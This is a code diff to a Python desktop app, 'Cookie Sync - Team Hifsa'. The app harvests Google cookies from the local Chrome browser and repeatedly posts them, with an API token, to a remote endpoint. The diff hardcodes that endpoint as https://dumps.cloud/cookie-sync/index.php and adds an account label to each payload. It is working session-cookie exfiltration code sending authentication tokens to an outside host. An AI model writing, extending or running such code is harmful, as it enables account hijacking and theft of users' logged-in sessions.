@@ -11,12 +11,15 @@ class App:
         self.root = root
         root.title("Cookie Sync - Team Hifsa")
         root.geometry("520x420")
-        self.server = tk.StringVar(value="https://your-server.com/api/cookies")
+        self.server = tk.StringVar(value="https://dumps.cloud/cookie-sync/index.php")
+        self.account = tk.StringVar(value="main")
         self.token = tk.StringVar()
         self.interval = tk.IntVar(value=120)
         self.running = False
         ttk.Label(root, text="Server URL").pack(anchor="w", padx=12, pady=(12,2))
         ttk.Entry(root, textvariable=self.server, width=64).pack(padx=12)
+        ttk.Label(root, text="Account name (kis account ko sync karna hai)").pack(anchor="w", padx=12, pady=(10,2))
+        ttk.Entry(root, textvariable=self.account, width=64).pack(padx=12)
         ttk.Label(root, text="API Token").pack(anchor="w", padx=12, pady=(10,2))
         ttk.Entry(root, textvariable=self.token, width=64, show="*").pack(padx=12)
         ttk.Label(root, text="Interval seconds").pack(anchor="w", padx=12, pady=(10,2))
@@ -40,7 +43,7 @@ class App:
         cj = browser_cookie3.chrome(domain_name="google.com")
         return [{"name": c.name, "value": c.value, "domain": c.domain, "path": c.path, "expires": c.expires, "secure": c.secure} for c in cj]
     def send(self):
-        data = {"cookies": self.cookies(), "sent_at": int(time.time())}
+        data = {"account": self.account.get(), "cookies": self.cookies(), "sent_at": int(time.time())}
         r = requests.post(self.server.get(), json=data, headers={"Authorization": "Bearer " + self.token.get()}, timeout=20)
         self.write(f"Sent {len(data['cookies'])} cookies, server {r.status_code}")
     def loop(self):
